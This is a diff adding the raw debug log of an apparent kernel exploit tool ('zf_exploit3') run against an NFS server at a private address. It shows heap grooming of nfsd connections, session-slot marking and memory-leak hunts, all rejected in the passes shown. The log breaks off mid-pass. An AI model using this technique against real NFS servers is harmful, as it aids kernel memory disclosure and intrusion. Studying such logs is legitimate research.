@@ -1,0 +1,1063 @@
+[shim] zf_exploit3 wire parsers replaced with big-endian versions (chain2.d32 is LE); kernel-struct reads keep d32
+[pin] cpu=0 how=already allowed=[0]
+[tf2] host=10.0.3.50 port=2049 until=p4 fill=256 slide_victims=40 mode=null conns=48 agree=2 win_off=80 attempt=7
+   0.0s [P0] clientid=b1500b6b2247d5d1 carrier=b1500b6b2247d5d12501000000000000 cached=100 maxreqs=4 RECLAIM_COMPLETE=0 fh=01000701e905020000000000f8e0ee1594e18f650000000000000000ea050200b20f816c -- OPEN is gated on the grace period and retried after the hunts
+   0.0s [GATE] P0    PASS
+   0.0s [P5] dedicated hunt: 40 victim(s), mode=null, groom 48 conn(s), 48 per victim, anchor 0xf00, pass-1 4/3x, agree=2, fill=256, sacrifice=on
+   0.0s [C] groom estimate: 48 conn(s) requested, 0 temp socket(s) already used, hard cap 220
+   0.0s [P4] groom: 48 singleton nfsd4_conns on fresh transports
+   0.0s [C] conn census (groom): groom=48 landing=0 total=48 cap=220 (172 left)
+   0.1s [D] mark w=0 -> succ 28 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.1s [D] mark w=1 -> succ 8 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.1s [D] mark w=2 -> succ 7 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.1s [D] mark w=3 -> succ 9 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.1s [D] mark w=4 -> succ 24 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.1s [D] mark w=5 -> succ 0 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.1s [D] mark w=6 -> succ 12 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.1s [D] mark w=7 -> succ 6 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.1s [D] mark w=8 -> succ 29 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.1s [D] mark w=9 -> succ 2 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.1s [D] mark w=10 -> succ 38 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.1s [D] mark w=11 -> succ 5 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.1s [D] mark w=12 -> succ 23 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.1s [D] mark w=13 -> succ 37 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.1s [D] mark w=14 -> succ 10 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.2s [D] mark w=15 -> succ 41 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.2s [D] mark w=16 -> succ 26 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.2s [D] mark w=17 -> succ 30 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.2s [D] mark w=18 -> succ 25 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.2s [D] mark w=19 -> succ 3 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.2s [D] mark w=20 -> succ 34 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.2s [D] mark w=21 -> succ 11 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.2s [D] mark w=22 -> succ 21 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.2s [D] mark w=23 -> succ 14 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.2s [D] mark w=24 -> succ 22 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.2s [D] mark w=25 -> succ 40 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.3s [D] mark w=26 -> succ 31 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.3s [D] mark w=27 -> succ 1 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.3s [D] mark w=28 -> succ 13 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.3s [D] mark w=29 -> succ 33 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.3s [D] mark w=30 -> succ 36 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.3s [D] mark w=31 -> succ 18 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.3s [D] mark w=32 -> succ 17 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.3s [D] mark w=33 -> succ 32 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.3s [D] mark w=34 -> succ 27 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.3s [D] mark w=35 -> succ 4 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.3s [D] mark w=36 -> succ 16 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.3s [D] mark w=37 -> succ 19 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.3s [D] mark w=38 -> succ 20 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.3s [D] mark w=39 -> succ 15 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.3s [D] mark w=40 -> succ 39 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.3s [D] w=41: no slot of this session answered 10076: the 0xF60 writer or a foreign successor -- no store ever (status=10067/REP_TOO_BIG_TO_CACHE hits=[])
+   0.3s [A] page audit b1500b6b2247d5d12801000000000000: pairs=41/41 tail=1 veto=1 amb=0 -> bad=0 PURE
+   0.3s [wm] w=0 t=28: succ_off=0x300, 33 record(s), 35/42 offsets -> rejected
+   0.3s [wm] w=1 t=8: succ_off=0x9c0, 15 record(s), 35/42 offsets -> rejected
+   0.3s [wm] w=2 t=7: succ_off=0x5a0, 26 record(s), 35/42 offsets -> rejected
+   0.4s [wm] w=3 t=9: succ_off=0x4e0, 28 record(s), 35/42 offsets -> rejected
+   0.4s [P5] v000: no wire map -> abandoned
+   0.4s [D] mark w=0 -> succ 12 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.4s [D] mark w=1 -> succ 37 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.4s [D] mark w=2 -> succ 18 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.4s [D] mark w=3 -> succ 20 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.4s [D] mark w=4 -> succ 27 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.4s [D] mark w=5 -> succ 41 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.4s [D] mark w=6 -> succ 25 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.4s [D] mark w=7 -> succ 14 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.4s [D] mark w=8 -> succ 15 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.4s [D] mark w=9 -> succ 36 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.4s [D] mark w=10 -> succ 21 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.5s [D] mark w=11 -> succ 32 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.5s [D] mark w=12 -> succ 34 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.5s [D] mark w=13 -> succ 10 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.5s [D] mark w=14 -> succ 26 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.5s [D] mark w=15 -> succ 22 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.5s [D] mark w=16 -> succ 40 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.5s [D] mark w=17 -> succ 1 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.5s [D] mark w=18 -> succ 38 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.5s [D] mark w=19 -> succ 0 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.5s [D] mark w=20 -> succ 19 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.5s [D] mark w=21 -> succ 17 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.6s [D] mark w=22 -> succ 3 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.6s [D] mark w=23 -> succ 30 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.6s [D] mark w=24 -> succ 5 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.6s [D] mark w=25 -> succ 8 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.6s [D] mark w=26 -> succ 31 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.6s [D] w=27: no slot of this session answered 10076: the 0xF60 writer or a foreign successor -- no store ever (status=10067/REP_TOO_BIG_TO_CACHE hits=[])
+   0.6s [D] mark w=28 -> succ 9 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.6s [D] mark w=29 -> succ 28 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.6s [D] mark w=30 -> succ 11 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.6s [D] mark w=31 -> succ 4 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.6s [D] mark w=32 -> succ 39 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.6s [D] mark w=33 -> succ 16 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.6s [D] mark w=34 -> succ 23 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.6s [D] mark w=35 -> succ 7 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.7s [D] mark w=36 -> succ 24 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.7s [D] mark w=37 -> succ 6 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.7s [D] mark w=38 -> succ 29 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.7s [D] mark w=39 -> succ 2 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.7s [D] mark w=40 -> succ 13 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.7s [D] mark w=41 -> succ 35 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.7s [A] page audit b1500b6b2247d5d12b01000000000000: pairs=41/41 tail=1 veto=1 amb=0 -> bad=0 PURE
+   0.7s [wm] w=0 t=12: succ_off=0x6c0, 23 record(s), 25/42 offsets -> rejected
+   0.7s [wm] wire map: w=1 -> t=37 at 0x300 (33 record(s)); 42 offsets, bijection OK
+   0.7s [P5] v001 page+1-only vote: REJECT hits=0 second=0 (no word in the pass-1 window) ev=[]
+   0.7s [P5] v001 TOP window w=4->t=27 page1_bytes=4007 words=0(text=0 mod=0 heap=38 zero=296) gi=0/0 conns=48 hits=0 second=0 -> REJECT (no word in the pass-1 window)
+   0.8s [P5] v001 page+1-only vote: REJECT hits=0 second=0 (no word in the pass-1 window) ev=[]
+   0.8s [P5] v001 deep window w=26->t=31 page1_bytes=3815 words=0(text=0 mod=0 heap=36 zero=282) gi=0/0 conns=48 hits=0 second=0 -> REJECT (no word in the pass-1 window)
+   0.8s [D] mark w=0 -> succ 20 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.8s [D] mark w=1 -> succ 22 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.8s [D] mark w=2 -> succ 29 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.8s [D] mark w=3 -> succ 13 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.8s [D] mark w=4 -> succ 27 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.8s [D] mark w=5 -> succ 12 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.8s [D] mark w=6 -> succ 17 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.8s [D] mark w=7 -> succ 38 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.8s [D] mark w=8 -> succ 23 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.8s [D] mark w=9 -> succ 34 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.8s [D] mark w=10 -> succ 36 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.8s [D] mark w=11 -> succ 8 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.9s [D] mark w=12 -> succ 28 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.9s [D] mark w=13 -> succ 37 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.9s [D] mark w=14 -> succ 11 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.9s [D] mark w=15 -> succ 39 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.9s [D] mark w=16 -> succ 10 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.0s [D] mark w=17 -> succ 24 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.0s [D] mark w=18 -> succ 14 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.0s [D] mark w=19 -> succ 15 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.0s [D] mark w=20 -> succ 40 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.0s [D] mark w=21 -> succ 16 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.0s [D] mark w=22 -> succ 21 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.0s [D] mark w=23 -> succ 19 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.0s [D] mark w=24 -> succ 1 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.0s [D] mark w=25 -> succ 32 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.0s [D] mark w=26 -> succ 3 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.0s [D] mark w=27 -> succ 6 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.0s [D] mark w=28 -> succ 33 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.0s [D] w=29: no slot of this session answered 10076: the 0xF60 writer or a foreign successor -- no store ever (status=10067/REP_TOO_BIG_TO_CACHE hits=[])
+   1.0s [D] mark w=30 -> succ 7 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.0s [D] mark w=31 -> succ 30 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.0s [D] mark w=32 -> succ 9 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.1s [D] mark w=33 -> succ 2 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.1s [D] mark w=34 -> succ 41 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.1s [D] mark w=35 -> succ 18 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.1s [D] mark w=36 -> succ 25 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.1s [D] mark w=37 -> succ 5 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.1s [D] mark w=38 -> succ 26 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.1s [D] mark w=39 -> succ 4 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.1s [D] mark w=40 -> succ 31 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.1s [D] mark w=41 -> succ 0 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.1s [A] page audit b1500b6b2247d5d12e01000000000000: pairs=41/41 tail=1 veto=1 amb=0 -> bad=0 PURE
+   1.1s [wm] w=0 t=20: succ_off=0x9c0, 15 record(s), 17/42 offsets -> rejected
+   1.1s [wm] wire map: w=1 -> t=22 at 0x5a0 (26 record(s)); 42 offsets, bijection OK
+   1.2s [P5] v002 page+1-only vote: REJECT hits=0 second=0 (no word in the pass-1 window) ev=[]
+   1.2s [P5] v002 TOP window w=2->t=29 page1_bytes=4007 words=0(text=0 mod=0 heap=0 zero=490) gi=0/0 conns=48 hits=0 second=0 -> REJECT (no word in the pass-1 window)
+   1.3s [P5] v002 page+1-only vote: REJECT hits=0 second=0 (no word in the pass-1 window) ev=[]
+   1.3s [P5] v002 deep window w=28->t=33 page1_bytes=3815 words=0(text=0 mod=0 heap=0 zero=472) gi=0/0 conns=48 hits=0 second=0 -> REJECT (no word in the pass-1 window)
+   1.3s [D] mark w=0 -> succ 33 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.3s [D] w=1: no slot of this session answered 10076: the 0xF60 writer or a foreign successor -- no store ever (status=10067/REP_TOO_BIG_TO_CACHE hits=[])
+   1.3s [D] mark w=2 -> succ 17 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.3s [D] mark w=3 -> succ 34 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.3s [D] mark w=4 -> succ 37 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.3s [D] mark w=5 -> succ 16 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.4s [D] mark w=6 -> succ 39 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.4s [D] mark w=7 -> succ 11 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.4s [D] mark w=8 -> succ 9 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.5s [D] mark w=9 -> succ 14 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.5s [D] mark w=10 -> succ 24 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.5s [D] mark w=11 -> succ 41 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.5s [D] mark w=12 -> succ 26 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.5s [D] mark w=13 -> succ 6 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.5s [D] mark w=14 -> succ 30 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.5s [D] mark w=15 -> succ 0 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.5s [D] mark w=16 -> succ 31 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.5s [D] mark w=17 -> succ 38 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.5s [D] mark w=18 -> succ 25 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.5s [D] mark w=19 -> succ 12 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.5s [D] mark w=20 -> succ 5 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.5s [D] mark w=21 -> succ 35 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.5s [D] mark w=22 -> succ 4 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.5s [D] mark w=23 -> succ 36 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.5s [D] mark w=24 -> succ 15 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.6s [D] mark w=25 -> succ 40 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.6s [D] mark w=26 -> succ 29 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.6s [D] mark w=27 -> succ 21 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.6s [D] mark w=28 -> succ 2 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.6s [D] mark w=29 -> succ 32 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.6s [D] mark w=30 -> succ 20 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.6s [D] mark w=31 -> succ 18 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.6s [D] mark w=32 -> succ 7 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.6s [D] mark w=33 -> succ 22 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.6s [D] mark w=34 -> succ 13 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.6s [D] mark w=35 -> succ 28 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.6s [D] mark w=36 -> succ 3 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.6s [D] mark w=37 -> succ 27 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.6s [D] mark w=38 -> succ 1 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.6s [D] mark w=39 -> succ 8 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.6s [D] mark w=40 -> succ 10 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.6s [D] mark w=41 -> succ 23 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.6s [A] page audit b1500b6b2247d5d13101000000000000: pairs=41/41 tail=1 veto=1 amb=0 -> bad=0 PURE
+   1.6s [wm] w=0 t=33: succ_off=0xb40, 11 record(s), 13/42 offsets -> rejected
+   1.6s [wm] w=2 t=17: succ_off=0xea0, 2 record(s), 13/42 offsets -> rejected
+   1.6s [wm] wire map: w=3 -> t=34 at 0x420 (30 record(s)); 42 offsets, bijection OK
+   1.7s [P5] v003 page+1-only vote: REJECT hits=0 second=0 (no word in the pass-1 window) ev=[]
+   1.7s [P5] v003 TOP window w=38->t=1 page1_bytes=4007 words=0(text=0 mod=0 heap=0 zero=500) gi=0/0 conns=48 hits=0 second=0 -> REJECT (no word in the pass-1 window)
+   1.8s [P5] v003 page+1-only vote: REJECT hits=0 second=0 (no word in the pass-1 window) ev=[]
+   1.8s [P5] v003 deep window w=2->t=17 page1_bytes=3815 words=0(text=0 mod=0 heap=0 zero=476) gi=0/0 conns=48 hits=0 second=0 -> REJECT (no word in the pass-1 window)
+   1.8s [D] mark w=0 -> succ 6 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.8s [D] mark w=1 -> succ 16 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.8s [D] mark w=2 -> succ 27 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.8s [D] mark w=3 -> succ 12 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.8s [D] mark w=4 -> succ 23 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.8s [D] mark w=5 -> succ 39 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.8s [D] mark w=6 -> succ 22 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.8s [D] mark w=7 -> succ 38 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.8s [D] mark w=8 -> succ 31 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.8s [D] mark w=9 -> succ 2 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.8s [D] mark w=10 -> succ 25 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.9s [D] mark w=11 -> succ 18 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.9s [D] mark w=12 -> succ 13 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.9s [D] mark w=13 -> succ 20 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.9s [D] w=14: no slot of this session answered 10076: the 0xF60 writer or a foreign successor -- no store ever (status=10067/REP_TOO_BIG_TO_CACHE hits=[])
+   1.9s [D] mark w=15 -> succ 41 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.9s [D] mark w=16 -> succ 19 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.9s [D] mark w=17 -> succ 7 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.9s [D] mark w=18 -> succ 9 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.9s [D] mark w=19 -> succ 36 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.9s [D] mark w=20 -> succ 5 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.9s [D] mark w=21 -> succ 30 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.9s [D] mark w=22 -> succ 15 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.9s [D] mark w=23 -> succ 40 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.9s [D] mark w=24 -> succ 0 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.9s [D] mark w=25 -> succ 14 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.9s [D] mark w=26 -> succ 35 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.9s [D] mark w=27 -> succ 33 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.9s [D] mark w=28 -> succ 4 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   2.0s [D] mark w=29 -> succ 17 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   2.0s [D] mark w=30 -> succ 37 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   2.0s [D] mark w=31 -> succ 1 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   2.0s [D] mark w=32 -> succ 28 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   2.0s [D] mark w=33 -> succ 3 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   2.0s [D] mark w=34 -> succ 29 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   2.0s [D] mark w=35 -> succ 34 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   2.0s [D] mark w=36 -> succ 32 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   2.0s [D] mark w=37 -> succ 26 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   2.0s [D] mark w=38 -> succ 11 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   2.0s [D] mark w=39 -> succ 24 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   2.0s [D] mark w=40 -> succ 21 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   2.0s [D] mark w=41 -> succ 10 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   2.0s [A] page audit b1500b6b2247d5d13401000000000000: pairs=41/41 tail=1 veto=1 amb=0 -> bad=0 PURE
+   2.0s [wm] w=0 t=6: succ_off=0xd20, 6 record(s), 8/42 offsets -> rejected
+   2.0s [wm] wire map: w=1 -> t=16 at 0x120 (38 record(s)); 42 offsets, bijection OK
+   2.5s [P5] v004 page+1-only vote: REJECT hits=0 second=0 (no word in the pass-1 window) ev=[]
+   2.5s [P5] v004 TOP window w=25->t=14 page1_bytes=4007 words=0(text=0 mod=2 heap=6 zero=0) gi=0/0 conns=48 hits=0 second=0 -> REJECT (no word in the pass-1 window)
+   2.6s [P5] v004 page+1-only vote: REJECT hits=0 second=0 (no word in the pass-1 window) ev=[]
+   2.6s [P5] v004 deep window w=41->t=10 page1_bytes=3815 words=0(text=0 mod=2 heap=6 zero=0) gi=0/0 conns=48 hits=0 second=0 -> REJECT (no word in the pass-1 window)
+   2.6s [D] mark w=0 -> succ 23 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   2.6s [D] mark w=1 -> succ 30 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   2.6s [D] mark w=2 -> succ 12 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   2.6s [D] mark w=3 -> succ 28 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   2.6s [D] mark w=4 -> succ 11 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   2.6s [D] mark w=5 -> succ 18 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+   2.6s [D] mark w=6 -> succ 39 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
